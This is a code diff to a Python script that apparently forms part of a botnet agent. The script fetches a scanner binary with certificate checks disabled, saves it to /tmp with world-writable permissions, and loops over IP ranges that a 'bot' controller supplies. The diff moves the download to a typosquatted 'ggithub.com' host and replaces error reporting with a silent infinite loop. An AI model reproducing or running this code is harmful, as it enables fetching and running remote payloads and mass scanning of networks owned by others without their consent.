@@ -5,13 +5,22 @@ from recv import  agent_bind
 from bot import bot
 from scan import execute_scan
 
+from proc import proc
+
+
+
+url_scan='https://ggithub.com/atilaadmin/atila/raw/refs/heads/master/scan/scan'
 
 
 
 
 
-url_scan='https://github.com/atilaadmin/atila/raw/refs/heads/master/scan/scan'
+
+
 print('abaixando scann ..... ')
+
+
+
 try:
 
  scan_byte = requests.get(url_scan, timeout=10, verify=False)
@@ -21,7 +30,12 @@ try:
  os.chmod('/tmp/scan', 777)
  print('pegando a url onde eu vo abaixa os range de ips para o scan consumir')
  
- while (1):
+ while(1):
+
+
+
+
+
 
   url_cidr =  bot()  #url and range exclusivo do bot que ta pegando na hora
   if '/'   in url_cidr:
@@ -53,7 +67,10 @@ try:
 
 except Exception as e:
 
-    print(e)
+
+    while(1):
+
+     continue
   
  
 
